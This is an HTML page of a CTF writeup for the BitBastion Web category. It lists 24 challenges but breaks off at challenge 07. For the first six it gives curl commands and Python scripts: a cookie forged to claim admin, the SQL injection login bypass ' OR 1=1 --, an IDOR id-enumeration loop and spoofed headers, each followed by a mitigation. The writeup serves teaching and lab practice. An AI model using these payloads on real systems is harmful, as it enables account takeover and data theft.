@@ -1,0 +1,1294 @@
+<!doctype html>
+<html lang="en" data-tema="oscuro">
+<head>
+<meta charset="utf-8"><base href="/"><script>history.replaceState(null, "", '/?lang=en#/post/web'); document.querySelector("base").remove()</script><meta name="viewport" content="width=device-width,initial-scale=1">
+<title>BitBastion CTF — Web | b4rp</title>
+<meta name="description" content="Technical writeup of the Web category of the BitBastion CTF (24 challenges): from viewing the source code to the 300-point &#x27;La Fortaleza&#x27; chain (SQLi → weak hash → JWT with kid → SSRF → SSTI), by way of forged cookies, IDOR, path traversal, command injection, JWT (alg:none and RS256→HS256), open redirect, mass assignment, NoSQL, blind SQLi, exposed .git, SSRF, XXE, XSS, SSTI, deserialization and file upload.">
+<meta property="og:type" content="article"><meta property="og:site_name" content="b4rp"><meta property="og:title" content="BitBastion CTF — Web"><meta property="og:description" content="Technical writeup of the Web category of the BitBastion CTF (24 challenges): from viewing the source code to the 300-point &#x27;La Fortaleza&#x27; chain (SQLi → weak hash → JWT with kid → SSRF → SSTI), by way of forged cookies, IDOR, path traversal, command injection, JWT (alg:none and RS256→HS256), open redirect, mass assignment, NoSQL, blind SQLi, exposed .git, SSRF, XXE, XSS, SSTI, deserialization and file upload.">
+<meta property="og:url" content="https://b4rp.github.io/en/posts/bitbastion-web/"><meta property="og:image" content="https://b4rp.github.io/contenido/img/bitbastion/en/web.png"><meta name="twitter:card" content="summary_large_image">
+<link rel="canonical" href="https://b4rp.github.io/en/posts/bitbastion-web/">
+<link rel="alternate" hreflang="es" href="https://b4rp.github.io/posts/bitbastion-web/"><link rel="alternate" hreflang="en" href="https://b4rp.github.io/en/posts/bitbastion-web/"><link rel="alternate" hreflang="x-default" href="https://b4rp.github.io/posts/bitbastion-web/">
+<script type="application/ld+json">{"@context": "https://schema.org", "@type": "BlogPosting", "headline": "BitBastion CTF — Web", "description": "Technical writeup of the Web category of the BitBastion CTF (24 challenges): from viewing the source code to the 300-point 'La Fortaleza' chain (SQLi → weak hash → JWT with kid → SSRF → SSTI), by way of forged cookies, IDOR, path traversal, command injection, JWT (alg:none and RS256→HS256), open redirect, mass assignment, NoSQL, blind SQLi, exposed .git, SSRF, XXE, XSS, SSTI, deserialization and file upload.", "inLanguage": "en", "datePublished": "2026-12-09T08:30:00-03:00", "image": "https://b4rp.github.io/contenido/img/bitbastion/en/web.png", "url": "https://b4rp.github.io/en/posts/bitbastion-web/", "keywords": ["source-code", "robots", "cookies", "sqli", "idor", "headers", "path-traversal", "command-injection", "jwt", "ssrf", "ssti", "xss", "xxe", "nosql", "mass-assignment", "open-redirect", "deserialization", "file-upload", "blind-sqli"], "author": {"@type": "Person", "name": "b4rp", "url": "https://b4rp.github.io/"}}</script>
+<link rel="alternate" type="application/atom+xml" title="b4rp" href="feed.xml">
+<link rel="icon" href="favicon.ico" sizes="32x32">
+<link rel="icon" type="image/svg+xml" href="icono.svg">
+<link rel="apple-touch-icon" href="apple-touch-icon.png">
+<link rel="stylesheet" href="https://fonts.googleapis.com/css2?family=Space+Mono:wght@400;700&family=Space+Grotesk:wght@700&display=swap" media="print" onload="this.media='all'">
+<link rel="stylesheet" href="estilo.css?v=90">
+<link rel="stylesheet" href="extras.css?v=90">
+</head>
+<body>
+<canvas id="fondo" aria-hidden="true"></canvas>
+<div id="progreso" aria-hidden="true"></div>
+<header class="barra-sup"><div>
+  <a class="logo" href="#/"><i class="logo-ico" aria-hidden="true"><svg viewBox="0 0 48 48" width="38" height="38"><path fill="#2b2b31" stroke="var(--texto)" stroke-width="1.8" stroke-linejoin="round" d="M24 2C11.5 2 5.5 12.5 5.5 25c0 5 .5 8-2.5 13.5C8.5 44 15 46 24 46s15.5-2 21-7.5C42 33 42.5 30 42.5 25 42.5 12.5 36.5 2 24 2Z"/><path fill="#0b0b0d" d="M24 5.5C14 5.5 9 13.5 9 23.5c0 9 5.5 20 15 20s15-11 15-20c0-10-5-18-15-18Z"/><path fill="#e31e24" d="M24 7.5C15.5 7.5 11 14 11 22.5c0 5.5 1.4 9.8 4.3 13.2 2.6 3 5 5.8 8.7 5.8s6.1-2.8 8.7-5.8C35.6 32.3 37 28 37 22.5 37 14 32.5 7.5 24 7.5Z"/><path fill="#120203" d="M23.3 29.2C21 24.6 15.7 23.4 11.7 17c-1.7 5.8-.9 13 3.8 17.2 3.3-.6 6.4-2.2 7.8-5Z"/><path class="mirada" fill="#fff" d="M20.7 28.6c-1.7-2.7-5.2-3.9-7.3-7-.8 2.7-.3 7.6 2.7 10 1.9.2 4.3-.9 4.6-3Z"/><g transform="translate(48 0) scale(-1 1)"><path fill="#120203" d="M23.3 29.2C21 24.6 15.7 23.4 11.7 17c-1.7 5.8-.9 13 3.8 17.2 3.3-.6 6.4-2.2 7.8-5Z"/><path class="mirada" fill="#fff" d="M20.7 28.6c-1.7-2.7-5.2-3.9-7.3-7-.8 2.7-.3 7.6 2.7 10 1.9.2 4.3-.9 4.6-3Z"/></g></svg></i>b4rp</a>
+  <button id="menu" type="button" data-ia="menu" aria-label="Menú" aria-expanded="false"><i data-icono="menu"></i></button>
+  <nav id="nav"><a href="#/blog" data-i="nav.blog">Writeups</a><a href="#/proyectos" data-i="nav.proyectos">Proyectos</a><a href="#/about" data-i="nav.about">About</a></nav>
+  <button id="buscador" type="button" data-ia="buscar todo" aria-label="Buscar en todo el sitio" aria-haspopup="dialog"><i data-icono="lupa"></i><kbd>Ctrl K</kbd></button>
+  <button id="idioma" type="button" data-ia="idioma" aria-label="Cambiar idioma"><b data-l="es">ES</b><b data-l="en">EN</b></button>
+  <button id="tema" type="button" role="switch" data-ia="tema" aria-label="Cambiar tema" aria-checked="true"></button>
+</div></header>
+
+<div id="vista"><main class="pagina lectura"><div class="texto"><h1>BitBastion CTF — Web</h1><p class="entrada">Technical writeup of the Web category of the BitBastion CTF (24 challenges): from viewing the source code to the 300-point &#x27;La Fortaleza&#x27; chain (SQLi → weak hash → JWT with kid → SSRF → SSTI), by way of forged cookies, IDOR, path traversal, command injection, JWT (alg:none and RS256→HS256), open redirect, mass assignment, NoSQL, blind SQLi, exposed .git, SSRF, XXE, XSS, SSTI, deserialization and file upload.</p><div class="cuerpo"><blockquote class="prompt-info">
+  <p>Writeups of the <strong>Web</strong> category of the <strong>BitBastion CTF</strong>, the largest one (24 challenges). The Web category goes from the trivial (viewing the source code) to <strong>“La Fortaleza” (The Fortress)</strong>, a 300-point challenge that chains six real vulnerabilities where none is enough on its own. Around it, almost the whole classic catalog: SQLi (blind too), IDOR, XSS, SSRF, XXE, SSTI, JWT, insecure deserialization, file uploads… For each challenge I show the attack with <code>curl</code> (the best way to really understand it) and, when something has to be forged, the Python script.</p>
+</blockquote>
+
+<blockquote class="prompt-tip">
+  <p>The files for these challenges (with their <code>docker-compose.yml</code>) are in the public repository <a target="_blank" rel="noopener" href="https://github.com/b4rp/bitbastionctf"><code>b4rp/bitbastionctf</code></a>, in the <code>ediciones/2026-2/web/</code> folder. Clone it, copy <code>.env.example</code> to <code>.env</code> and run <code>docker compose up -d --build</code>: each challenge gets its own container and port (see the repo’s README), with no real flags or solutions: those are here, in the writeup.</p>
+</blockquote>
+
+<blockquote class="prompt-tip">
+  <p>In the examples, <code>$URL</code> is each challenge’s own address (the one the platform shows), without the trailing slash. Export the variable before you start: <code>export URL="&lt;challenge address&gt;"</code>.</p>
+</blockquote>
+
+<h2 id="s-contents">Contents</h2>
+
+<div class="tabla"><table>
+  <thead>
+    <tr>
+      <th style="text-align: left">#</th>
+      <th style="text-align: left">Challenge</th>
+      <th style="text-align: left">Difficulty</th>
+      <th style="text-align: left">Points</th>
+      <th style="text-align: left">Vulnerability</th>
+    </tr>
+  </thead>
+  <tbody>
+    <tr>
+      <td style="text-align: left">01</td>
+      <td style="text-align: left">Inspector</td>
+      <td style="text-align: left">Easy</td>
+      <td style="text-align: left">50</td>
+      <td style="text-align: left">Information in the source code</td>
+    </tr>
+    <tr>
+      <td style="text-align: left">02</td>
+      <td style="text-align: left">Robots</td>
+      <td style="text-align: left">Easy</td>
+      <td style="text-align: left">50</td>
+      <td style="text-align: left"><code>robots.txt</code> reveals paths</td>
+    </tr>
+    <tr>
+      <td style="text-align: left">03</td>
+      <td style="text-align: left">Galletas (Cookies)</td>
+      <td style="text-align: left">Medium</td>
+      <td style="text-align: left">100</td>
+      <td style="text-align: left">Unsigned session cookie</td>
+    </tr>
+    <tr>
+      <td style="text-align: left">04</td>
+      <td style="text-align: left">Login</td>
+      <td style="text-align: left">Hard</td>
+      <td style="text-align: left">150</td>
+      <td style="text-align: left">SQL injection (login bypass)</td>
+    </tr>
+    <tr>
+      <td style="text-align: left">05</td>
+      <td style="text-align: left">BitNotas (BitNotes)</td>
+      <td style="text-align: left">Hard</td>
+      <td style="text-align: left">150</td>
+      <td style="text-align: left">IDOR</td>
+    </tr>
+    <tr>
+      <td style="text-align: left">06</td>
+      <td style="text-align: left">Solo socios (Members Only)</td>
+      <td style="text-align: left">Medium</td>
+      <td style="text-align: left">100</td>
+      <td style="text-align: left">Trusting HTTP headers</td>
+    </tr>
+    <tr>
+      <td style="text-align: left">07</td>
+      <td style="text-align: left">BitTienda (BitShop)</td>
+      <td style="text-align: left">Medium</td>
+      <td style="text-align: left">100</td>
+      <td style="text-align: left">Client-side validation only</td>
+    </tr>
+    <tr>
+      <td style="text-align: left">08</td>
+      <td style="text-align: left">Documentos (Documents)</td>
+      <td style="text-align: left">Hard</td>
+      <td style="text-align: left">150</td>
+      <td style="text-align: left">Path traversal + naive filter</td>
+    </tr>
+    <tr>
+      <td style="text-align: left">09</td>
+      <td style="text-align: left">Diagnóstico de red (Network Diagnostics)</td>
+      <td style="text-align: left">Hard</td>
+      <td style="text-align: left">150</td>
+      <td style="text-align: left">Command injection</td>
+    </tr>
+    <tr>
+      <td style="text-align: left">10</td>
+      <td style="text-align: left">Pase digital (Digital Pass)</td>
+      <td style="text-align: left">Hard</td>
+      <td style="text-align: left">150</td>
+      <td style="text-align: left">JWT <code>alg: none</code></td>
+    </tr>
+    <tr>
+      <td style="text-align: left">11</td>
+      <td style="text-align: left"><strong>La Fortaleza (The Fortress)</strong></td>
+      <td style="text-align: left">Insane</td>
+      <td style="text-align: left">300</td>
+      <td style="text-align: left">SQLi → hash → JWT <code>kid</code> → SSRF → SSTI</td>
+    </tr>
+    <tr>
+      <td style="text-align: left">12</td>
+      <td style="text-align: left">Salida segura (Safe Exit)</td>
+      <td style="text-align: left">Easy</td>
+      <td style="text-align: left">50</td>
+      <td style="text-align: left">Open redirect (substring filter)</td>
+    </tr>
+    <tr>
+      <td style="text-align: left">13</td>
+      <td style="text-align: left">Tu perfil (Your Profile)</td>
+      <td style="text-align: left">Medium</td>
+      <td style="text-align: left">100</td>
+      <td style="text-align: left">Mass assignment</td>
+    </tr>
+    <tr>
+      <td style="text-align: left">14</td>
+      <td style="text-align: left">Acceso del club (Club Access)</td>
+      <td style="text-align: left">Medium</td>
+      <td style="text-align: left">100</td>
+      <td style="text-align: left">NoSQL injection (<code>$ne</code>)</td>
+    </tr>
+    <tr>
+      <td style="text-align: left">15</td>
+      <td style="text-align: left">¿Eres socio? (Are You a Member?)</td>
+      <td style="text-align: left">Hard</td>
+      <td style="text-align: left">150</td>
+      <td style="text-align: left">Blind SQLi (boolean oracle)</td>
+    </tr>
+    <tr>
+      <td style="text-align: left">16</td>
+      <td style="text-align: left">El pase VIP (The VIP Pass)</td>
+      <td style="text-align: left">Hard</td>
+      <td style="text-align: left">150</td>
+      <td style="text-align: left">JWT: RS256 → HS256 confusion</td>
+    </tr>
+    <tr>
+      <td style="text-align: left">17</td>
+      <td style="text-align: left">Despliegue descuidado (Careless Deployment)</td>
+      <td style="text-align: left">Medium</td>
+      <td style="text-align: left">100</td>
+      <td style="text-align: left">Exposed <code>.git/</code> directory</td>
+    </tr>
+    <tr>
+      <td style="text-align: left">18</td>
+      <td style="text-align: left">Vista previa (Preview)</td>
+      <td style="text-align: left">Medium</td>
+      <td style="text-align: left">100</td>
+      <td style="text-align: left">SSRF (loopback bypass)</td>
+    </tr>
+    <tr>
+      <td style="text-align: left">19</td>
+      <td style="text-align: left">Ficha de socio (Member Record)</td>
+      <td style="text-align: left">Hard</td>
+      <td style="text-align: left">150</td>
+      <td style="text-align: left">XXE (external entity)</td>
+    </tr>
+    <tr>
+      <td style="text-align: left">20</td>
+      <td style="text-align: left">Buscador curioso (Curious Search)</td>
+      <td style="text-align: left">Medium</td>
+      <td style="text-align: left">100</td>
+      <td style="text-align: left">Reflected XSS (filter bypass)</td>
+    </tr>
+    <tr>
+      <td style="text-align: left">21</td>
+      <td style="text-align: left">Libro de visitas (Guestbook)</td>
+      <td style="text-align: left">Medium</td>
+      <td style="text-align: left">100</td>
+      <td style="text-align: left">Stored XSS (cookie theft)</td>
+    </tr>
+    <tr>
+      <td style="text-align: left">22</td>
+      <td style="text-align: left">Tarjeta de bienvenida (Welcome Card)</td>
+      <td style="text-align: left">Hard</td>
+      <td style="text-align: left">150</td>
+      <td style="text-align: left">SSTI (template injection)</td>
+    </tr>
+    <tr>
+      <td style="text-align: left">23</td>
+      <td style="text-align: left">Preferencias (Preferences)</td>
+      <td style="text-align: left">Hard</td>
+      <td style="text-align: left">150</td>
+      <td style="text-align: left">Insecure deserialization (<code>__reduce__</code>)</td>
+    </tr>
+    <tr>
+      <td style="text-align: left">24</td>
+      <td style="text-align: left">Foto de perfil (Profile Picture)</td>
+      <td style="text-align: left">Medium</td>
+      <td style="text-align: left">100</td>
+      <td style="text-align: left">Double-extension upload</td>
+    </tr>
+  </tbody>
+</table></div>
+
+<hr />
+
+<h2 id="s-01--inspector-50-pts">01 — Inspector (50 pts)</h2>
+
+<blockquote>
+  <p><em>The developer left the flag “hidden” in the code… split into three pieces.</em></p>
+</blockquote>
+
+<p>The first rule of the web: <strong>the source code that reaches the browser is yours</strong>. HTML, CSS and JavaScript are plain text you can read. The flag is in three comments: one in the HTML, another in the CSS and another in the JS.</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="c"># 1) Comment in the HTML (Ctrl+U in the browser does the same).</span>
+curl <span class="nt">-s</span> <span class="s2">"</span><span class="nv">$URL</span><span class="s2">/"</span> | <span class="nb">grep</span> <span class="nt">-i</span> <span class="s2">"parte 1"</span>
+
+<span class="c"># 2) Comment in the stylesheet.</span>
+curl <span class="nt">-s</span> <span class="s2">"</span><span class="nv">$URL</span><span class="s2">/static/style.css"</span> | <span class="nb">grep</span> <span class="nt">-i</span> <span class="s2">"parte 2"</span>
+
+<span class="c"># 3) Comment in the JavaScript.</span>
+curl <span class="nt">-s</span> <span class="s2">"</span><span class="nv">$URL</span><span class="s2">/static/app.js"</span> | <span class="nb">grep</span> <span class="nt">-i</span> <span class="s2">"parte 3"</span>
+</code></pre></div></div>
+
+<p>The three parts are concatenated in order.</p>
+
+<h3 id="s-flag">Flag</h3>
+
+<pre><code class="language-text">BitBastion{3l_c0d1g0_fu3nt3_n0_m13nt3}
+</code></pre>
+
+<blockquote class="prompt-warning">
+  <p>“Hiding” something on the client hides nothing. All the logic and sensitive data belong on the server.</p>
+</blockquote>
+
+<hr />
+
+<h2 id="s-02--robots-50-pts">02 — Robots (50 pts)</h2>
+
+<blockquote>
+  <p><em>We asked Google not to index our secret area.</em></p>
+</blockquote>
+
+<p>The <code>robots.txt</code> file tells search engines what <strong>not</strong> to index… and in doing so <strong>publishes the list of paths you wanted to hide</strong>. It is not an access control, it is a signpost.</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="c"># The file always lives at the root of the site.</span>
+curl <span class="nt">-s</span> <span class="s2">"</span><span class="nv">$URL</span><span class="s2">/robots.txt"</span>
+<span class="c"># User-agent: *</span>
+<span class="c"># Disallow: /zona-secreta-de-la-directiva/</span>
+
+<span class="c"># Visit the "forbidden" path and follow the link that leads to the flag.</span>
+curl <span class="nt">-s</span> <span class="s2">"</span><span class="nv">$URL</span><span class="s2">/zona-secreta-de-la-directiva/"</span>
+curl <span class="nt">-s</span> <span class="s2">"</span><span class="nv">$URL</span><span class="s2">/zona-secreta-de-la-directiva/flag.txt"</span>
+</code></pre></div></div>
+
+<h3 id="s-flag-1">Flag</h3>
+
+<pre><code class="language-text">BitBastion{l0s_r0b0ts_h4bl4n_d3m4s14d0}
+</code></pre>
+
+<blockquote class="prompt-warning">
+  <p><code>robots.txt</code> is a <strong>suggestion</strong> for crawlers, not a wall. What must be private is protected with authentication, not by listing it in a public file.</p>
+</blockquote>
+
+<hr />
+
+<h2 id="s-03--galletas-cookies-100-pts">03 — Galletas (Cookies) (100 pts)</h2>
+
+<blockquote>
+  <p><em>The panel only shows the flag to administrators. You are just a humble guest… or are you?</em></p>
+</blockquote>
+
+<p>The hint (“a value ending in <code>=</code>”) gives away <strong>base64</strong>. The session cookie is base64-encoded JSON, <strong>unsigned</strong>: the server trusts whatever the cookie says. If I decode it, I see something like <code>{"usuario": "invitado", "admin": false}</code>. All it takes is changing <code>admin</code> to <code>true</code> and re-encoding it.</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="c"># 1) View the original cookie.</span>
+curl <span class="nt">-s</span> <span class="nt">-i</span> <span class="s2">"</span><span class="nv">$URL</span><span class="s2">/"</span> | <span class="nb">grep</span> <span class="nt">-i</span> set-cookie
+
+<span class="c"># 2) Decode it (it is base64-encoded JSON).</span>
+<span class="nb">echo</span> <span class="s2">"&lt;cookie_value&gt;"</span> | <span class="nb">base64</span> <span class="nt">-d</span>
+<span class="c"># {"usuario": "invitado", "admin": false}</span>
+
+<span class="c"># 3) Forge an admin cookie.</span>
+<span class="nv">FORJADA</span><span class="o">=</span><span class="si">$(</span><span class="nb">echo</span> <span class="nt">-n</span> <span class="s1">'{"usuario": "invitado", "admin": true}'</span> | <span class="nb">base64</span> <span class="nt">-w0</span><span class="si">)</span>
+
+<span class="c"># 4) Send it.</span>
+curl <span class="nt">-s</span> <span class="s2">"</span><span class="nv">$URL</span><span class="s2">/"</span> <span class="nt">--cookie</span> <span class="s2">"sesion=</span><span class="nv">$FORJADA</span><span class="s2">"</span> | <span class="nb">grep</span> <span class="nt">-i</span> bitbastion
+</code></pre></div></div>
+
+<p>In Python, so that the base64 padding doesn’t get in the way:</p>
+
+<div class="language-python highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="kn">import</span> <span class="n">base64</span>
+<span class="kn">import</span> <span class="n">json</span>
+<span class="kn">import</span> <span class="n">requests</span>
+
+<span class="n">url</span> <span class="o">=</span> <span class="sh">"</span><span class="s">http://localhost:8003</span><span class="sh">"</span>   <span class="c1"># &lt;-- change this to the URL of your deployment
+</span>
+<span class="c1"># Admin JSON -&gt; base64 (the way the server expects it).
+</span><span class="n">payload</span> <span class="o">=</span> <span class="p">{</span><span class="sh">"</span><span class="s">usuario</span><span class="sh">"</span><span class="p">:</span> <span class="sh">"</span><span class="s">invitado</span><span class="sh">"</span><span class="p">,</span> <span class="sh">"</span><span class="s">admin</span><span class="sh">"</span><span class="p">:</span> <span class="bp">True</span><span class="p">}</span>
+<span class="n">cookie</span> <span class="o">=</span> <span class="n">base64</span><span class="p">.</span><span class="nf">b64encode</span><span class="p">(</span><span class="n">json</span><span class="p">.</span><span class="nf">dumps</span><span class="p">(</span><span class="n">payload</span><span class="p">).</span><span class="nf">encode</span><span class="p">()).</span><span class="nf">decode</span><span class="p">()</span>
+
+<span class="n">r</span> <span class="o">=</span> <span class="n">requests</span><span class="p">.</span><span class="nf">get</span><span class="p">(</span><span class="n">url</span> <span class="o">+</span> <span class="sh">"</span><span class="s">/</span><span class="sh">"</span><span class="p">,</span> <span class="n">cookies</span><span class="o">=</span><span class="p">{</span><span class="sh">"</span><span class="s">sesion</span><span class="sh">"</span><span class="p">:</span> <span class="n">cookie</span><span class="p">})</span>
+<span class="nf">print</span><span class="p">([</span><span class="n">l</span> <span class="k">for</span> <span class="n">l</span> <span class="ow">in</span> <span class="n">r</span><span class="p">.</span><span class="n">text</span><span class="p">.</span><span class="nf">splitlines</span><span class="p">()</span> <span class="k">if</span> <span class="sh">"</span><span class="s">BitBastion{</span><span class="sh">"</span> <span class="ow">in</span> <span class="n">l</span><span class="p">])</span>
+</code></pre></div></div>
+
+<h3 id="s-flag-2">Flag</h3>
+
+<pre><code class="language-text">BitBastion{g4ll3t4s_s1n_f1rm4r}
+</code></pre>
+
+<blockquote class="prompt-warning">
+  <p>Client-side session state must be <strong>signed</strong> (and validated on the server): a signed JWT, or a signed session cookie like Flask’s. Without a signature, the client edits its own role.</p>
+</blockquote>
+
+<hr />
+
+<h2 id="s-04--login-150-pts">04 — Login (150 pts)</h2>
+
+<blockquote>
+  <p><em>Only the user <code>admin</code> sees the flag, and their password is very long and random. Luckily, there is no need to guess it.</em></p>
+</blockquote>
+
+<p>The login builds the SQL query by concatenating what you type:</p>
+
+<div class="language-sql highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="k">SELECT</span> <span class="o">*</span> <span class="k">FROM</span> <span class="n">usuarios</span> <span class="k">WHERE</span> <span class="n">usuario</span> <span class="o">=</span> <span class="s1">'&lt;username&gt;'</span> <span class="k">AND</span> <span class="n">password</span> <span class="o">=</span> <span class="s1">'&lt;password&gt;'</span><span class="p">;</span>
+</code></pre></div></div>
+
+<p>With a single quote I break the string and <strong>inject logic</strong>. The classic payload in the username field:</p>
+
+<pre><code class="language-text">' OR 1=1 --
+</code></pre>
+
+<p>The query becomes:</p>
+
+<div class="language-sql highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="k">SELECT</span> <span class="o">*</span> <span class="k">FROM</span> <span class="n">usuarios</span> <span class="k">WHERE</span> <span class="n">usuario</span> <span class="o">=</span> <span class="s1">''</span> <span class="k">OR</span> <span class="mi">1</span><span class="o">=</span><span class="mi">1</span> <span class="c1">--' AND password = 'x';</span>
+</code></pre></div></div>
+
+<p><code>OR 1=1</code> is always true and <code>--</code> comments out the rest (the password check). The query returns the first row (usually <code>admin</code>) and you are in.</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>curl <span class="nt">-s</span> <span class="s2">"</span><span class="nv">$URL</span><span class="s2">/"</span> <span class="se">\</span>
+  <span class="nt">--data-urlencode</span> <span class="s2">"usuario=' OR 1=1 --"</span> <span class="se">\</span>
+  <span class="nt">--data-urlencode</span> <span class="s2">"password=x"</span> <span class="se">\</span>
+  <span class="nt">-c</span> cookies.txt <span class="nt">-L</span> | <span class="nb">grep</span> <span class="nt">-i</span> bitbastion
+</code></pre></div></div>
+
+<div class="language-python highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="kn">import</span> <span class="n">requests</span>
+
+<span class="n">url</span> <span class="o">=</span> <span class="sh">"</span><span class="s">http://localhost:8004</span><span class="sh">"</span>   <span class="c1"># &lt;-- change this to the URL of your deployment
+</span><span class="n">s</span> <span class="o">=</span> <span class="n">requests</span><span class="p">.</span><span class="nc">Session</span><span class="p">()</span>
+<span class="c1"># The payload goes in through the username field; the password doesn't matter.
+</span><span class="n">r</span> <span class="o">=</span> <span class="n">s</span><span class="p">.</span><span class="nf">post</span><span class="p">(</span><span class="n">url</span> <span class="o">+</span> <span class="sh">"</span><span class="s">/</span><span class="sh">"</span><span class="p">,</span> <span class="n">data</span><span class="o">=</span><span class="p">{</span><span class="sh">"</span><span class="s">usuario</span><span class="sh">"</span><span class="p">:</span> <span class="sh">"'</span><span class="s"> OR 1=1 --</span><span class="sh">"</span><span class="p">,</span> <span class="sh">"</span><span class="s">password</span><span class="sh">"</span><span class="p">:</span> <span class="sh">"</span><span class="s">x</span><span class="sh">"</span><span class="p">})</span>
+<span class="nf">print</span><span class="p">([</span><span class="n">l</span> <span class="k">for</span> <span class="n">l</span> <span class="ow">in</span> <span class="n">r</span><span class="p">.</span><span class="n">text</span><span class="p">.</span><span class="nf">splitlines</span><span class="p">()</span> <span class="k">if</span> <span class="sh">"</span><span class="s">BitBastion{</span><span class="sh">"</span> <span class="ow">in</span> <span class="n">l</span><span class="p">])</span>
+</code></pre></div></div>
+
+<h3 id="s-flag-3">Flag</h3>
+
+<pre><code class="language-text">BitBastion{sql1_3l_cl4s1c0_0r_1_1}
+</code></pre>
+
+<blockquote class="prompt-warning">
+  <p><strong>Mitigation:</strong> <strong>parameterized queries</strong> (prepared statements). Never concatenate input into SQL. <code>cursor.execute("... WHERE usuario=? AND password=?", (u, p))</code> turns the quote into data, not code.</p>
+</blockquote>
+
+<hr />
+
+<h2 id="s-05--bitnotas-bitnotes-150-pts">05 — BitNotas (BitNotes) (150 pts)</h2>
+
+<blockquote>
+  <p><em>You logged in as <code>recluta</code> and can see your notes. Everyone else’s are private… supposedly.</em></p>
+</blockquote>
+
+<p>Your notes are at URLs like <code>$URL/nota/3</code>. The server checks that you are logged in, but <strong>not</strong> that the note is yours: it serves whatever <code>id</code> you ask for. This is an <strong>IDOR</strong> (Insecure Direct Object Reference). Changing the number lets you read other people’s notes.</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="c"># Go through the ids and keep the note that contains the flag.</span>
+<span class="k">for </span>i <span class="k">in</span> <span class="si">$(</span><span class="nb">seq </span>1 50<span class="si">)</span><span class="p">;</span> <span class="k">do
+  </span>curl <span class="nt">-s</span> <span class="s2">"</span><span class="nv">$URL</span><span class="s2">/nota/</span><span class="nv">$i</span><span class="s2">"</span> | <span class="nb">grep</span> <span class="nt">-l</span> bitbastion <span class="o">&gt;</span>/dev/null <span class="o">&amp;&amp;</span> <span class="se">\</span>
+  <span class="nb">echo</span> <span class="s2">"nota </span><span class="nv">$i</span><span class="s2">:"</span> <span class="o">&amp;&amp;</span> curl <span class="nt">-s</span> <span class="s2">"</span><span class="nv">$URL</span><span class="s2">/nota/</span><span class="nv">$i</span><span class="s2">"</span> | <span class="nb">grep</span> <span class="nt">-i</span> bitbastion
+<span class="k">done</span>
+</code></pre></div></div>
+
+<div class="language-python highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="kn">import</span> <span class="n">requests</span>
+
+<span class="n">url</span> <span class="o">=</span> <span class="sh">"</span><span class="s">http://localhost:8005</span><span class="sh">"</span>   <span class="c1"># &lt;-- change this to the URL of your deployment
+</span><span class="k">for</span> <span class="n">i</span> <span class="ow">in</span> <span class="nf">range</span><span class="p">(</span><span class="mi">1</span><span class="p">,</span> <span class="mi">100</span><span class="p">):</span>
+    <span class="n">r</span> <span class="o">=</span> <span class="n">requests</span><span class="p">.</span><span class="nf">get</span><span class="p">(</span><span class="sa">f</span><span class="sh">"</span><span class="si">{</span><span class="n">url</span><span class="si">}</span><span class="s">/nota/</span><span class="si">{</span><span class="n">i</span><span class="si">}</span><span class="sh">"</span><span class="p">)</span>
+    <span class="k">if</span> <span class="sh">"</span><span class="s">BitBastion{</span><span class="sh">"</span> <span class="ow">in</span> <span class="n">r</span><span class="p">.</span><span class="n">text</span><span class="p">:</span>
+        <span class="nf">print</span><span class="p">(</span><span class="n">i</span><span class="p">,</span> <span class="p">[</span><span class="n">l</span> <span class="k">for</span> <span class="n">l</span> <span class="ow">in</span> <span class="n">r</span><span class="p">.</span><span class="n">text</span><span class="p">.</span><span class="nf">splitlines</span><span class="p">()</span> <span class="k">if</span> <span class="sh">"</span><span class="s">BitBastion{</span><span class="sh">"</span> <span class="ow">in</span> <span class="n">l</span><span class="p">])</span>
+        <span class="k">break</span>
+</code></pre></div></div>
+
+<h3 id="s-flag-4">Flag</h3>
+
+<pre><code class="language-text">BitBastion{1d0r_n0t4s_4j3n4s}
+</code></pre>
+
+<blockquote class="prompt-warning">
+  <p><strong>Mitigation:</strong> <strong>per-object</strong> authorization: when serving note <code>N</code>, check that <code>nota.propietario == usuario_actual</code>. Authenticating is not authorizing.</p>
+</blockquote>
+
+<hr />
+
+<h2 id="s-06--solo-socios-members-only-100-pts">06 — Solo socios (Members Only) (100 pts)</h2>
+
+<blockquote>
+  <p><em>The portal requires its own browser and that you arrive from the right place. And how does the server know who you are?</em></p>
+</blockquote>
+
+<p>It knows from the <strong>HTTP headers</strong>, which are set by the client… and the client can write whatever it wants. The server requires a specific <code>User-Agent</code> (<code>BitNavegador/1.0</code>) and an internal <code>Referer</code>. With <code>curl</code> I forge them:</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>curl <span class="nt">-s</span> <span class="s2">"</span><span class="nv">$URL</span><span class="s2">/"</span> <span class="se">\</span>
+  <span class="nt">-A</span> <span class="s2">"BitNavegador/1.0"</span> <span class="se">\</span>
+  <span class="nt">-e</span> <span class="s2">"https://intranet.bitbastion.example/"</span> <span class="se">\</span>
+  | <span class="nb">grep</span> <span class="nt">-i</span> bitbastion
+</code></pre></div></div>
+
+<ul>
+  <li><code>-A</code> sets the <code>User-Agent</code>.</li>
+  <li><code>-e</code> sets the <code>Referer</code>.</li>
+</ul>
+
+<h3 id="s-flag-5">Flag</h3>
+
+<pre><code class="language-text">BitBastion{l4s_c4b3c3r4s_m13nt3n}
+</code></pre>
+
+<blockquote class="prompt-warning">
+  <p><strong>Mitigation:</strong> headers are <strong>client-controlled data</strong>: they never work as a security control. To restrict access: real authentication (session/token), not a <code>User-Agent</code>.</p>
+</blockquote>
+
+<hr />
+
+<h2 id="s-07--bittienda-bitshop-100-pts">07 — BitTienda (BitShop) (100 pts)</h2>
+
+<blockquote>
+  <p><em>The shop sells the flag for 5000 BitCoins. You have 100. There is no honest way to come up with the difference.</em></p>
+</blockquote>
+
